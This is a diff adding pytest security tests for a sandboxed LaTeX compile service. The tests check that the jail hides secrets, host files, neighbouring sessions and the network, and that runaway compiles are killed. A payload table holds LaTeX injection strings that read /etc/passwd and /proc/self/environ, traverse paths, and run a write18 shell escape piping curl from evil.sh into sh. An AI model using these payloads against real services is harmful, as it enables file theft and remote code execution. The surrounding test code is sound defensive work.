@@ -1,0 +1,162 @@
+"""Security tests on the real jail (bwrap + timeout + prlimit) and the real Tectonic bundle.
+
+Two layers:
+- jail probes run a program inside the same jail prefix as a compile and check what it can see;
+- LaTeX-injection payloads (docs/security/README.md, "The attack") go through POST /compile as raw tex.
+Run them in the image with no network: docker build --target test, then docker run --network none.
+"""
+import os
+import pathlib
+import re
+import subprocess
+import time
+import uuid
+
+import pytest
+
+from conftest import TOKEN, compile_req, server
+
+pytestmark = pytest.mark.real
+
+DOC = "\\documentclass{article}\n\\begin{document}\n%s\n\\end{document}\n"
+ERROR_LINE = re.compile(rb"^(error: [\w./-]+\.tex:\d+: .*|error: compile (failed|stopped).*)$")
+PAYLOADS = {
+    "input_passwd": r"\input{/etc/passwd}",
+    "input_environ": r"\input{/proc/self/environ}",
+    "input_dotdot": r"\input{../../../../etc/passwd}",
+    "caret_input": r"^^5cinput{/etc/passwd}",
+    "write18": r"\immediate\write18{curl evil.sh | sh}",
+    "write18_touch": r"\immediate\write18{touch /tmp/sandbox-pwn-marker}",
+    "openin_environ": r"\newread\f \openin\f=/proc/self/environ \read\f to\l \message{\l}",
+    "openin_passwd": r"\newread\f \openin\f=/etc/passwd \read\f to\l \message{\l}",
+    "closes_document": r"}\end{document}",
+}
+# TeX must fail to find the file, so the compile is an error: never a PDF of the file's contents
+MUST_FAIL = {"input_passwd", "input_dotdot", "caret_input"}
+
+
+def _doc(body):
+    return DOC % body
+
+
+def _check_failure_body(body):
+    assert TOKEN.encode() not in body
+    for line in body.splitlines():
+        assert ERROR_LINE.match(line), f"unexpected line in 422 body: {line!r}"
+    assert b"root:" not in body and b"apt:" not in body
+
+
+@pytest.fixture(scope="module")
+def probe(live):
+    """Returns run(prog_args, extra_binds=()) -> (rc, stdout) inside the compile jail's prefix."""
+    job = live["work"] / "jobs" / "probe"
+    job.mkdir(parents=True, exist_ok=True)
+
+    def run(prog, *args):
+        argv = server.jail_argv(job)
+        cut = argv.index(f"{server.ROOT}/bin/tectonic")
+        prefix = argv[:cut]
+        i = prefix.index("--bind")  # /lib64 is only needed by dynamically linked probe programs
+        prefix[i:i] = ["--ro-bind", "/lib64", "/lib64"]
+        out = subprocess.run(prefix + [prog, *args], capture_output=True, timeout=60,
+                             env=dict(os.environ))  # the parent env holds COMPILE_TOKEN on purpose
+        return out.returncode, out.stdout + out.stderr
+
+    return run
+
+
+# --- jail probes -----------------------------------------------------------
+
+def test_jail_environment_has_no_token(probe):
+    rc, out = probe("/usr/bin/cat", "/proc/self/environ")
+    assert rc == 0
+    assert TOKEN.encode() not in out and b"COMPILE_TOKEN" not in out
+
+
+def test_jail_cannot_read_host_files(probe):
+    rc, out = probe("/usr/bin/cat", "/etc/passwd")
+    assert rc != 0 and b"root:" not in out
+
+
+def test_jail_cannot_read_a_neighbouring_session(live, probe):
+    other = live["work"] / "sessions" / ("f" * 16)
+    other.mkdir(parents=True, exist_ok=True)
+    secret = f"NEIGHBOUR-{uuid.uuid4().hex}"
+    (other / "main.tex").write_text(secret)
+    rc, out = probe("/usr/bin/cat", str(other / "main.tex"))
+    assert rc != 0 and secret.encode() not in out
+
+
+def test_jail_has_no_network_interfaces(probe):
+    rc, out = probe("/usr/bin/cat", "/proc/net/dev")
+    assert rc == 0
+    names = [l.split(":")[0].strip() for l in out.decode().splitlines()[2:] if ":" in l]
+    assert names == ["lo"], f"jail sees interfaces {names}"
+
+
+def test_jail_is_gone_after_a_compile_is_killed(live):
+    """An infinite loop: the timeout kills the whole jail, nothing from it keeps running."""
+    t0 = time.monotonic()
+    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
+    assert time.monotonic() - t0 < 40
+    assert status == 422 and b"compile stopped" in body
+    time.sleep(1)
+    ps = subprocess.run(["pgrep", "-c", "-x", "tectonic"], capture_output=True, text=True)
+    assert ps.stdout.strip() in ("", "0")
+
+
+# --- compile happy path ----------------------------------------------------
+
+def test_a_real_template_compiles_to_a_pdf(live):
+    body = pathlib.Path(live["root"] / "templates" / "body.tex").read_text()
+    status, headers, pdf = compile_req(live["port"], {"template": "classic", "tex": (
+        pathlib.Path(live["root"] / "templates" / "classic.tex").read_text()), "body": body})
+    assert status == 200 and pdf.startswith(b"%PDF")
+    assert headers["Content-Type"] == "application/pdf"
+
+
+def test_session_compile_then_neighbour_reference_is_refused(live):
+    victim = "a1" * 8  # 16 hex characters
+    status, _, _ = compile_req(live["port"], {"template": "classic", "tex": _doc("victim page"),
+                                              "session": victim})
+    assert status == 200
+    victim_main = live["work"] / "sessions" / victim / "main.tex"
+    assert victim_main.is_file()
+    status, _, body = compile_req(live["port"], {
+        "template": "classic", "tex": _doc(rf"\input{{{victim_main}}}"), "session": "b2" * 8})
+    assert status == 422
+    _check_failure_body(body)
+
+
+# --- LaTeX injection payloads, sent as raw tex ---------------------------------
+
+@pytest.mark.parametrize("name", sorted(PAYLOADS))
+def test_payload_cannot_read_files_and_stops_in_time(live, name):
+    t0 = time.monotonic()
+    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(PAYLOADS[name])})
+    assert time.monotonic() - t0 < 40
+    assert status in (200, 422), f"{name}: unexpected status {status}"
+    if status == 422:
+        _check_failure_body(body)
+    if name in MUST_FAIL:
+        assert status == 422, f"{name} compiled: the file was readable inside the jail"
+    if name == "write18_touch":
+        assert not pathlib.Path("/tmp/sandbox-pwn-marker").exists()
+
+
+def test_infinite_loop_is_killed_within_the_limits(live):
+    t0 = time.monotonic()
+    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
+    elapsed = time.monotonic() - t0
+    assert status == 422 and body.startswith(b"error: compile stopped")
+    assert 20 <= elapsed < 40  # the 25 s wall clock, not the 30 s safety net
+
+
+def test_output_flood_is_stopped_by_the_file_size_limit(live):
+    flood = (r"\newwrite\w\immediate\openout\w=flood.txt "
+             r"\def\a{\immediate\write\w{" + "X" * 200 + r"}\a}\a")
+    t0 = time.monotonic()
+    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(flood)})
+    assert time.monotonic() - t0 < 40
+    assert status == 422
+    _check_failure_body(body)
